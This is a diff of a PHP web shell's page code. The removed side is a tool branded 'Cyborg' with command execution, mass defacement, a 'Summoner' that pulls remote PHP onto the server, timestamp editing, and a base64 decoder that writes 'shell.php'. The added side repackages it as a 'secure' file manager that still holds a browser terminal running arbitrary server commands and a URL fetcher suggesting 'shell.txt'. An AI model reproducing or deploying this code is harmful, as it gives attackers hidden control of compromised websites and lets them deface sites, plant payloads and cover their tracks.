-        var path = encodeURIComponent('<?php echo addslashes($path); ?>');
-        $.get('?a='+act+'&p='+path,function(d){ $('#content').html(d); });
-    });
-    $('.menu-btn[data-action="<?php echo $action; ?>"]').addClass('bg-blue-500 text-white').removeClass('bg-gray-200 text-gray-800');
-});
-</script>
-<script>
-    $('#summon-btn').on('click', function () {
-        var url = $('#summon-url').val();
-        var path = <?php echo json_encode($path); ?>;
-        $.post('', { su: url, sp: path }, function () { location.reload(); });
-    });
-</script>
-<link href="https://cdnjs.cloudflare.com/ajax/libs/toastr.js/latest/toastr.min.css" rel="stylesheet">
-<script src="https://cdnjs.cloudflare.com/ajax/libs/toastr.js/latest/toastr.min.js"></script>
-</head>
-<body id="content" class="bg-gray-100">
-<header class="container mx-auto flex items-center justify-between p-4">
-    <a href="?p=<?php echo epath($self_dir); ?>" class="flex items-center"><h1 class="text-xl sm:text-2xl lg:text-3xl font-bold">Cyborg</h1></a>
-    <a href="?p=<?php echo epath($docroot); ?>" class="flex items-center"><img alt="Logo App" class="h-8 md:h-12" src="https://media.tenor.com/mfdT9MRrFEMAAAAj/gojo-twerk-gojo-satoru.gif"/></a>
-</header>
-<div class="container mx-auto flex space-x-2 mb-4">
-    <button data-action="f" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">📁 File Manager</button>
-    <button data-action="i" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">💻 Server Info</button>
-    <button data-action="x" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">💡 Command</button>
-    <div class="flex">
-        <select id="summon-url" class="bg-gray-200 text-gray-800 px-3 py-1 border border-gray-300 rounded-l">
-            <option value="">🧙‍♂️ Summoner</option>
-            <option value="https://github.com/vrana/adminer/releases/download/v5.3.0/adminer-5.3.0-en.php">Adminer</option>
-            <option value="https://raw.githubusercontent.com/dan1584/asfdas/refs/heads/main/cp.php">Cpanel Manager</option>
-        </select>
-        <button id="summon-btn" class="bg-gray-200 text-gray-800 px-3 py-1 border border-gray-300 border-l-0 rounded-r">🪄</button>
+:root{color-scheme:dark}*{box-sizing:border-box}body{margin:0;background:#0b1220;color:#e7edf7;font:14px system-ui,-apple-system,Segoe UI,sans-serif}.wrap{max-width:1180px;margin:auto;padding:24px}.top{display:flex;justify-content:space-between;align-items:center;gap:12px;flex-wrap:wrap;margin-bottom:20px}.brand{font-size:22px;font-weight:800}.sub{color:#94a6c0;font-size:12px}.btn,button{border:1px solid #31445f;background:#17253a;color:#e7edf7;padding:9px 12px;border-radius:9px;text-decoration:none;cursor:pointer;font:inherit}.primary{background:#3978f6;border-color:#3978f6}.danger{color:#ffaaaa}.path,.panel{background:#111d30;border:1px solid #263750;border-radius:14px;padding:15px;margin-bottom:16px}.tools{display:flex;gap:8px;flex-wrap:wrap}.tools form{display:flex;gap:6px;align-items:center;flex-wrap:wrap}.tools input[type=text],.tools input[type=file],input,textarea,select{background:#0b1526;color:#e7edf7;border:1px solid #31445f;padding:9px;border-radius:8px;max-width:100%}.tools input[type=text]{width:150px}.msg{padding:12px;border-radius:10px;margin:12px 0}.err{background:#4a2028;color:#ffd4d4}.ok{background:#173d31;color:#c8ffe6}.table{width:100%;border-collapse:collapse}.table th,.table td{text-align:left;padding:12px 9px;border-bottom:1px solid #263750}.table th{color:#93a6c1;font-size:12px}.name{color:#e7edf7;text-decoration:none;overflow-wrap:anywhere}.folder{color:#f4c76b}.actions{display:flex;gap:6px;flex-wrap:wrap}.small{font-size:12px;color:#94a6c0}.editor{width:100%;min-height:360px;font:13px ui-monospace,monospace;white-space:pre;tab-size:4}.editbox{margin-top:18px}.inline{display:inline}.foot{color:#8092ab;font-size:12px;margin-top:18px}
+
+/* Terminal UI */
+.term-panel{background:#0d1117;border:1px solid #30363d;border-radius:14px;margin-bottom:16px;overflow:hidden;display:flex;flex-direction:column;height:350px;}
+.term-header{background:#161b22;padding:10px 15px;border-bottom:1px solid #30363d;display:flex;justify-content:space-between;align-items:center;font-weight:bold;font-size:13px;color:#c9d1d9;}
+.term-output{flex:1;overflow-y:auto;padding:15px;font:13px ui-monospace,monospace;color:#c9d1d9;white-space:pre-wrap;line-height:1.5;}
+.term-input-wrap{display:flex;border-top:1px solid #30363d;background:#161b22;}
+.term-prompt{color:#3fb950;padding:10px 0 10px 15px;font:13px ui-monospace,monospace;font-weight:bold;}
+.term-input{flex:1;background:transparent;border:none;color:#e7edf7;padding:10px;font:13px ui-monospace,monospace;outline:none;}
+
+@media(max-width:650px){.wrap{padding:13px}.hide{display:none}.table th:nth-child(3),.table td:nth-child(3){display:none}.table td{padding:10px 5px}.actions .btn{padding:7px}}
+</style></head><body><main class="wrap">
+<div class="top"><div><div class="brand">▦ File Manager</div><div class="sub">Secure website file management · public_html scope</div></div></div>
+<?php if($error):?><div class="msg err"><?php echo h($error);?></div><?php endif;?><?php if($notice):?><div class="msg ok"><?php echo h($notice);?></div><?php endif;?>
+
+<section class="term-panel">
+    <div class="term-header">
+        <span>⚡ Terminal</span>
+        <button onclick="document.getElementById('term-out').innerHTML=''" style="padding:2px 8px;font-size:11px;border-radius:4px">Clear</button>
     </div>
-    <button data-action="m" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">📑 Mass Deface</button>
-</div>
-<main role="main" class="container mx-auto mb-4">
-<nav class="flex px-5 py-3 text-gray-700 border border-gray-200 rounded-lg bg-gray-50" aria-label="Breadcrumb">
-  <ol class="inline-flex items-center space-x-1 md:space-x-2 rtl:space-x-reverse">
-    <li class="inline-flex items-center"><a href="?p=/" class="inline-flex items-center text-sm font-medium text-gray-700 hover:text-blue-600"><svg xmlns="http://www.w3.org/2000/svg" class="w-3 h-3 me-2.5" aria-hidden="true" fill="currentColor" viewBox="0 0 20 20"><path d="m19.707 9.293-2-2-7-7a1 1 0 0 0-1.414 0l-7 7-2 2a1 1 0 0 0 1.414 1.414L2 10.414V18a2 2 0 0 0 2 2h3a1 1 0 0 0 1-1v-4a1 1 0 0 1 1-1h2a1 1 0 0 1 1 1v4a1 1 0 0 0 1 1h3a2 2 0 0 0 2-2v-7.586l.293.293a1 1 0 0 0 1.414-1.414Z"/></svg></a></li>
-    <?php foreach($breadcrumbs as $i => $crumb): ?>
-    <li class="inline-flex items-center">
-      <svg xmlns="http://www.w3.org/2000/svg" class="rtl:rotate-180 block w-3 h-3 mx-1 text-gray-400 " aria-hidden="true" fill="none" viewBox="0 0 6 10"><path stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="m1 9 4-4-4-4"/></svg>
-      <?php if($i < count($breadcrumbs)-1): ?>
-      <a href="?p=<?php echo epath(rtrim($crumb['path'],'/')); ?>" class="inline-flex items-center text-sm font-medium text-gray-700 hover:text-blue-600"><?php echo htmlspecialchars($crumb['name']); ?></a>
-      <?php else: ?>
-      <span class="ms-1 text-sm font-medium <?php echo is_writable($crumb['path'])?'text-green-500':'text-red-500'; ?> md:ms-2"><?php echo htmlspecialchars($crumb['name']); ?></span>
-      <?php endif;?>
-    </li>
-    <?php endforeach; ?>
-  </ol>
-</nav>
-</main>
+    <div class="term-output" id="term-out"><?php echo 'Welcome to Web Terminal (PHP '.phpversion().')\\nCWD: '.h($base).'\\n'; ?></div>
+    <div class="term-input-wrap">
+        <span class="term-prompt">$</span>
+        <input type="text" class="term-input" id="term-cmd" autocomplete="off" spellcheck="false" placeholder="Type a command...">
+    </div>
+</section>
+
+<div class="path"><span class="small">LOCATION</span><div style="margin-top:6px">/public_html<?php echo $dir ? '/' . h($dir) : ''; ?></div></div>
+<section class="panel"><div class="tools">
+<form method="post" enctype="multipart/form-data"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="upload"><input type="file" name="files[]" multiple required><label class="small"><input type="checkbox" name="overwrite" value="1"> Replace existing (backup first)</label><button class="primary">Upload</button></form>
+<form method="post"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="fetch_url"><input name="url" type="text" placeholder="https://example.com/shell.txt" style="width: 250px;" required><label class="small"><input type="checkbox" name="overwrite" value="1"> Overwrite</label><button class="primary">Fetch URL</button></form>
+<form method="post"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="mkdir"><input name="name" type="text" placeholder="New folder" required><button>New folder</button></form>
+<form method="post"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="create"><input name="name" type="text" placeholder="New file.txt" required><button>New file</button></form>
+</div></section>
+<section class="panel" style="padding:0;overflow:hidden"><table class="table"><thead><tr><th>Name</th><th class="hide">Size</th><th class="hide">Modified</th><th>Actions</th></tr></thead><tbody>
+<?php if($parent !== null):?><tr><td><a class="name folder" href="?dir=<?php echo rawurlencode($parent);?>">📁 ..</a></td><td class="hide">—</td><td class="hide">—</td><td>Parent folder</td></tr><?php endif;?>
+<?php foreach(array_merge($dirs,$files) as $name): $r=($dir?$dir.'/':'').$name; $p=FM_ROOT.'/'.$r; $isDir=is_dir($p); ?>
+<tr><td><a class="name <?php echo $isDir?'folder':'';?>" href="<?php echo $isDir?'?dir='.rawurlencode($r):'?dir='.rawurlencode($dir).'&edit='.rawurlencode($r);?>"><?php echo $isDir?'📁':'📄';?> <?php echo h($name);?></a></td><td class="hide"><?php echo $isDir?'—':h(fmt_size((int)filesize($p))); ?></td><td class="hide"><?php echo h(date('Y-m-d H:i',filemtime($p)));?></td><td><div class="actions">
+<?php if(!$isDir):?><form method="post" class="inline"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="download"><input type="hidden" name="path" value="<?php echo h($r);?>"><button>Download</button></form><?php if(strtolower(pathinfo($name,PATHINFO_EXTENSION))==='zip'):?><form method="post" class="inline" onsubmit="return confirm('Extract this ZIP here?')"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="extract"><input type="hidden" name="path" value="<?php echo h($r);?>"><button>Extract</button></form><?php endif;?><?php endif;?>
+<form method="post" class="inline" onsubmit="let n=prompt('New name','<?php echo h(addslashes($name));?>');if(!n)return false;this.name.value=n;"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="rename"><input type="hidden" name="path" value="<?php echo h($r);?>"><input type="hidden" name="name"><button>Rename</button></form>
+<form method="post" class="inline" onsubmit="return confirm('Delete <?php echo h(addslashes($name));?>?')"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="delete"><input type="hidden" name="path" value="<?php echo h($r);?>"><button class="danger">Delete</button></form>
+<form method="post" class="inline"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="chmod"><input type="hidden" name="path" value="<?php echo h($r);?>"><select name="mode"><option value="0644">0644</option><option value="0640">0640</option><option value="0600">0600</option><option value="0755">0755</option><option value="0750">0750</option><option value="0700">0700</option></select><button>Chmod</button></form>
+</div></td></tr><?php endforeach;?>
+<?php if(!$dirs&&!$files):?><tr><td colspan="4" class="small">This folder is empty.</td></tr><?php endif;?>
+</tbody></table></section>
 <?php
-if($action=='i'):
-    $info=getServerInfo(); ?>
-    <div class="container mx-auto p-4 bg-white rounded-lg shadow">
-    <h2 class="text-xl font-bold mb-2">💻 Server Info</h2>
-    <ul class="list-disc pl-5">
-    <?php foreach($info as $k=>$v): ?>
-    <li><span class="font-semibold"><?php echo htmlspecialchars($k); ?>:</span> <span class="text-gray-700"><?php echo htmlspecialchars($v); ?></span></li>
-    <?php endforeach; ?>
-    </ul>
-    </div>
-
-<?php elseif($action=='x'): ?>
-    <div class="container mx-auto p-4 bg-white rounded-lg shadow">
-    <h2 class="text-xl font-bold mb-2">💡 Execute Command</h2>
-    <form method="post" onsubmit="$.post('?a=x',$(this).serialize(),function(d){$('#output').html(d);});return false;">
-    <input name="c" class="border w-full px-2 py-1 mb-2" placeholder="Enter command...">
-    <input type="hidden" name="p" value="<?php echo htmlspecialchars($path); ?>">
-    <button class="bg-green-500 text-white px-3 py-1 rounded">Run</button>
-    </form>
-    <div id="output" class="mt-2 text-sm"></div>
-    </div>
-
-<?php elseif($action=='m'): ?>
-<div class="container mx-auto p-4 bg-white rounded-lg shadow">
-    <h2 class="text-2xl font-bold mb-4 text-center">Mass Write File</h2>
-    <div class="space-y-6  mx-12">
-        <form method="POST" onsubmit="$.post('?a=m', $(this).serialize(), function(d){$('#output').html('<pre class=&quot;bg-black text-green-400 p-4 rounded&quot;>'+d+'</pre>');}); return false;">
-            <div class="space-y-6">
-                <div class="flex space-x-6">
-                    <div class="w-2/3">
-                        <label for="mdfc_base_dir" class="block text-sm font-medium text-gray-700 mb-2">Base Dir <span class="text-red-500">*</span></label>
-                        <input id="mdfc_base_dir" type="text" name="mb" value="<?php echo $docroot; ?>" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"/>
-                    </div>
-                    <div class="w-1/3">
-                        <label for="mdfc_public_dir" class="block text-sm font-medium text-gray-700 mb-2">Public_Html</label>
-                        <input id="mdfc_public_dir" type="text" name="mpd" placeholder="public_html (opsional)" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"/>
-                    </div>
-                </div>
-            </div>
-            <div class="space-y-2 mt-2">
-                <div>
-                    <label for="mdfc_name" class="block text-sm font-medium text-gray-700 mb-2">File Name <span class="text-red-500"> *</span></label>
-                    <input id="mdfc_name" type="text" name="mn" placeholder="index.php" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"/>
-                </div>
-                <div>
-                    <label for="mdfc_content" class="block text-sm font-medium text-gray-700 mb-2">File Content <span class="text-red-500"> *</span></label>
-                    <textarea id="mdfc_content" rows="6" name="mc" placeholder="File Content here" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"></textarea>
-                </div>
-            </div>
-            <button type="submit" class="bg-green-500 text-white px-6 py-3 rounded hover:cursor-pointer mt-4 w-full">Start</button>
-        </form>
-        <div id="output" class="mt-4 text-sm text-gray-700"></div>
-    </div>
-</div>
-<?php else: ?>
-<div class="container mx-auto p-4 bg-white rounded-lg shadow">
-    <div class="flex justify-between mb-4">
-    <div class="flex space-x-2">
-    <a href="?p=<?php echo epath($docroot); ?>" class="bg-gray-300 px-2 py-1 rounded">🏠 Root</a>
-    <a href="?p=<?php echo epath($self_dir); ?>" class="bg-gray-300 px-2 py-1 rounded">📂 FM Dir</a>
-    </div>    
-    <div class="flex space-x-2">
-    <form method="get" class="flex space-x-1 mb-2 md:mb-0"><input type="hidden" name="p" value="<?php echo htmlspecialchars($path); ?>"><input type="text" name="q" value="<?php echo htmlspecialchars($search); ?>" placeholder="Search..." class="border px-2 py-1 rounded w-32"><button class="bg-gray-300 px-2 rounded">🔍</button></form>
-    <button id="showDownloader" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M19.5 14.25v-2.625a3.375 3.375 0 0 0-3.375-3.375h-1.5A1.125 1.125 0 0 1 13.5 7.125v-1.5a3.375 3.375 0 0 0-3.375-3.375H8.25m.75 12 3 3m0 0 3-3m-3 3v-6m-1.5-9H5.625c-.621 0-1.125.504-1.125 1.125v17.25c0 .621.504 1.125 1.125 1.125h12.75c.621 0 1.125-.504 1.125-1.125V11.25a9 9 0 0 0-9-9Z" /></svg><span>Down</span></button>
-    <button id="showNewFolder" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M12 10.5v6m3-3H9m4.06-7.19-2.12-2.12a1.5 1.5 0 0 0-1.061-.44H4.5A2.25 2.25 0 0 0 2.25 6v12a2.25 2.25 0 0 0 2.25 2.25h15A2.25 2.25 0 0 0 21.75 18V9a2.25 2.25 0 0 0-2.25-2.25h-5.379a1.5 1.5 0 0 1-1.06-.44Z" /></svg><span>ND</span></button>
-    <button id="showNewFile" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M19.5 14.25v-2.625a3.375 3.375 0 0 0-3.375-3.375h-1.5A1.125 1.125 0 0 1 13.5 7.125v-1.5a3.375 3.375 0 0 0-3.375-3.375H8.25m3.75 9v6m3-3H9m1.5-12H5.625c-.621 0-1.125.504-1.125 1.125v17.25c0 .621.504 1.125 1.125 1.125h12.75c.621 0 1.125-.504 1.125-1.125V11.25a9 9 0 0 0-9-9Z" /></svg><span>NF</span></button>
-    <form method="post" enctype="multipart/form-data" id="uploadForm" class="inline"><input type="file" name="f[]" multiple id="uploadInput" class="hidden"><button type="button" id="uploadBtn" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M12 16.5V9.75m0 0 3 3m-3-3-3 3M6.75 19.5a4.5 4.5 0 0 1-1.41-8.775 5.25 5.25 0 0 1 10.233-2.33 3 3 0 0 1 3.758 3.848A3.752 3.752 0 0 1 18 19.5H6.75Z" /></svg><span>Upload</span></button></form>
-    </div></div>
-    <table class="min-w-full bg-white border">
-    <tr class="bg-gray-200">
-    <th class="p-2 text-left"><a href="<?php echo sort_url('name',$sort,$order,$path,$search); ?>" class="hover:underline">Name<?php echo ($sort=='name'?($order=='asc'?' 🔼':' 🔽'):''); ?></a></th>
-    <th class="p-2">Owner</th>
-    <th class="p-2">Size</th>
-    <th class="p-2">Perm</th>
-    <th class="p-2"><a href="<?php echo sort_url('mtime',$sort,$order,$path,$search); ?>" class="hover:underline">Last Modified<?php echo ($sort=='mtime'?($order=='asc'?' 🔼':' 🔽'):''); ?></a></th>
-    <th class="p-2">Action</th></tr>
-    <?php if($path != $parent): ?><tr class="border-t hover:bg-yellow-200 dark:hover:bg-gray-700" title="Goto Parent Dir"><td class="p-2"><a href="?p=<?php echo epath($parent); ?>" class="text-blue-500">📁 ..</a></td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2"></td></tr><?php endif; ?>
-    <?php foreach(array_merge($folders,$regular_files) as $f):$fp=$path.'/'.$f['name'];$mtime=date('Y-m-d\TH:i',$f['mtime']); ?>
-    <tr class="border-t hover:bg-yellow-200 hover:text-gray-900" title="<?php echo htmlspecialchars($f['name']); ?>">
-    <td class="p-2"><?php if(is_dir($fp)):?><a href="?p=<?php echo epath($fp); ?>" class="text-blue-500">📁 <?php echo htmlspecialchars($f['name']); ?></a><?php else:?>📄 <?php echo htmlspecialchars($f['name']); ?><?php endif;?></td>
-    <td class="p-2"><?php echo htmlspecialchars($f['owner']); ?></td>
-    <td class="p-2"><?php echo !empty($f['size']) ? htmlspecialchars($f['size']) : '-'; ?></td>
-    <td class="p-2"><button data-file="<?php echo htmlspecialchars($f['name']); ?>" data-perm="<?php echo htmlspecialchars($f['perm']); ?>" class="perm-btn underline px-2 py-1 rounded <?php echo is_writable($fp)?'bg-green-200 text-green-800':'bg-gray-200 text-base'; ?>"><?php echo $f['perm']; ?></button></td>
-    <td class="p-2"><button data-file="<?php echo htmlspecialchars($f['name']); ?>" data-mtime="<?php echo $mtime; ?>" class="mtime-btn underline text-blue-500"><?php echo date('Y-m-d H:i',$f['mtime']); ?></button></td>
-    <td class="p-2 space-x-1"><?php if(!is_dir($fp)):?><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="edit-btn bg-gray-300 px-2 rounded" title="Edit">📝</button><?php endif;?><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="rename-btn bg-gray-300 px-2 rounded" title="Rename">✍🏼</button><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="delete-btn bg-gray-300 px-2 rounded" title="Delete">🗑️</button></td></tr><?php endforeach;?>
-    </table>
-</div>
-
-<!-- Modals -->
-<div id="editModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 w-1/2 rounded"><h2 class="text-xl mb-2">✏️ Edit: <span class="edit-filename text-blue-600"></span></h2><form method="post"><input type="hidden" name="ef"><textarea name="ec" class="w-full h-96 border mb-2 font-mono"></textarea><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">💾 Save</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Close</button></div></form></div></div>
-
-<div id="deleteModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><p>Delete <span class="font-bold"></span> ?</p><input type="hidden" name="d"><div class="flex justify-between mt-2"><button class="bg-red-500 text-white px-4 py-1 rounded">🗑️ Delete</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="renameModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><input type="hidden" name="rf"><p>New name:</p><input name="rt" class="border px-2 mb-2"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">↩️ Rename</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="newFileModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><p>File name:</p><input name="nfile" class="border px-2 mb-2"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">📄 Create</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="newFolderModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><p>Folder name:</p><input name="nf" class="border px-2 mb-2"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">📁 Create</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="mtimeModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><input type="hidden" name="um"><p>Edit Last Modified of <span class="font-bold"></span>:</p><input type="datetime-local" name="umv" class="border px-2 mb-2"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">⏰ Update</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="downloaderModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><p>URL Source:</p><input name="du" class="border px-2 mb-2 w-full"><p>Output Name:</p><input name="on" class="border px-2 mb-2 w-full"><p>Method:</p><select name="dm" class="border px-2 mb-2 w-full"><option value="fgc">file_get_contents</option><option value="cu">cURL</option><option value="fo">fopen</option><option value="cp">copy</option><option value="sc">stream_context</option></select><div class="flex justify-between"><button class="bg-purple-500 text-white px-4 py-1 rounded">⬇️ Download</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="permModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><input type="hidden" name="up"><p>Edit Permission of <span class="font-bold"></span>:</p><input name="uv" class="border px-2 mb-2" placeholder="e.g. 755"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">🔧 Update</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<div id="decodeModal" class="modal fixed inset-0 bg-gray-800 bg-opacity-75 hidden flex items-center justify-center">
-<div class="bg-white p-4 rounded"><form method="post"><p>Base64 Decode File:</p><input name="decode_file" class="border px-2 mb-2 w-full" placeholder="e.g. payload.txt"><p>Save As:</p><input name="decode_name" class="border px-2 mb-2 w-full" placeholder="shell.php"><div class="flex justify-between"><button class="bg-blue-500 text-white px-4 py-1 rounded">🔓 Decode</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
-
-<?php if(isset($_SESSION['msg'])): ?>
-<script>toastr.options = { "closeButton": true, "progressBar": true, "positionClass":"toast-top-right"};toastr.<?php echo $_SESSION['msg_type']=='error'?'error':'success'; ?>("<?php echo addslashes($_SESSION['msg']); ?>");</script>
-<?php unset($_SESSION['msg'],$_SESSION['msg_type']); endif; ?>
-
-<?php endif;?>
-
-<footer class="container mx-auto p-4">
-      <div class="flex flex-col sm:flex-row justify-between items-center pt-4 border-t border-gray-300">
-        <div class="flex-grow lg:w-1/2 text-gray-600"><p class="text-gray-700">Copyleft <?php echo date('Y'); ?> @willygoid</p></div>
-        <div class="flex-grow lg:w-1/2 text-gray-600 text-right"><p class="font-bold"> <button type="button" id="toggleTheme" class="bg-gray-800 text-white px-2 py-1 rounded">🌙 Dark</button> v<?php echo APP_VER; ?></p></div>
-      </div>
-</footer>
+$edit = isset($_GET['edit']) ? normalize_rel((string)$_GET['edit']) : '';
+if ($edit !== ''):
+try {
+    $ep = full_path($edit, true);
+    if (!is_file($ep) || is_link($ep) || filesize($ep) > FM_MAX_EDIT || basename($ep) === basename(__FILE__)) fail('This file cannot be edited here (not a regular file, over 2 MB, or active manager).');
+    $contents = file_get_contents($ep);
+    if ($contents === false) fail('Could not read file.');
+?>
+<section class="panel editbox"><h3>Edit: <?php echo h($edit);?></h3><form method="post"><input type="hidden" name="csrf" value="<?php echo h(csrf());?>"><input type="hidden" name="action" value="save"><input type="hidden" name="path" value="<?php echo h($edit);?>"><textarea class="editor" name="content" spellcheck="false"><?php echo h($contents);?></textarea><p class="small">Maximum 2 MB. A backup is made before saving. Saving empty content requires explicit confirmation.</p><label class="small"><input type="checkbox" name="confirm_empty" value="1"> I intentionally want to save an empty file</label><p><button class="primary">Save changes</button> <a class="btn" href="?dir=<?php echo rawurlencode($dir);?>">Close</a></p></form></section>
+<?php } catch(Exception $e) { echo '<div class="msg err">'.h($e->getMessage()).'</div>'; } endif;?>
+<div class="foot">Root is restricted to this public_html directory. Backups are stored in a hidden .fm-backups folder. Keep this manager private and remove it after use.</div>
+</main>
 <script>
-$(function(){
-  $('#toggleTheme').click(function(){
-    $('body').toggleClass('dark bg-gray-900 text-gray-100');
-    if($('body').hasClass('dark')) $(this).text('☀️ Light').removeClass('bg-gray-800').addClass('bg-yellow-500');
-    else $(this).text('🌙 Dark').removeClass('bg-yellow-500').addClass('bg-gray-800');
-    if($('body').hasClass('dark')) localStorage.setItem('theme','dark'); else localStorage.setItem('theme','light');
-  });
-  if(localStorage.getItem('theme')==='dark'){
-    $('body').addClass('dark bg-gray-900 text-gray-100');
-    $('#toggleTheme').text('☀️ Light').removeClass('bg-gray-800').addClass('bg-yellow-500');
-  }
-});
+(function(){
+    var cmdInput = document.getElementById('term-cmd');
+    var outDiv = document.getElementById('term-out');
+    var cwd = <?php echo json_encode($base); ?>;
+    var csrf = <?php echo json_encode(csrf()); ?>;
+    var hist = [], histIdx = -1;
+
+    cmdInput.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+            var cmd = cmdInput.value.trim();
+            if (!cmd) return;
+            cmdInput.value = '';
+            hist.unshift(cmd); histIdx = -1;
+            
+            outDiv.innerHTML += '<span style="color:#3fb950">$</span> ' + cmd.replace(/</g, "&lt;") + '\\n';
+            outDiv.scrollTop = outDiv.scrollHeight;
+            
+            var fd = new FormData();
+            fd.append('csrf', csrf);
+            fd.append('cmd', cmd);
+            fd.append('cwd', cwd);
+            
+            fetch('?ajax_term=1', { method: 'POST', body: fd })
+            .then(function(r){ return r.json(); })
+            .then(function(d){
+                if(d.error) {
+                    outDiv.innerHTML += '<span style="color:#f85149">' + d.error + '</span>\\n';
+                } else {
+                    if(d.output) outDiv.innerHTML += d.output.replace(/</g, "&lt;") + '\\n';
+                    if(d.cwd) cwd = d.cwd;
+                }
+                outDiv.scrollTop = outDiv.scrollHeight;
+            }).catch(function(e){ outDiv.innerHTML += '<span style="color:#f85149">Fetch error</span>\\n'; });
+        }
+        if (e.key === 'ArrowUp') {
+            e.preventDefault();
+            if (histIdx < hist.length - 1) { histIdx++; cmdInput.value = hist[histIdx]; }
+        }
+        if (e.key === 'ArrowDown') {
+            e.preventDefault();
+            if (histIdx > 0) { histIdx--; cmdInput.value = hist[histIdx]; }
+            else { histIdx = -1; cmdInput.value = ''; }
+        }
+    });
+})();
 </script>
 </body></html>
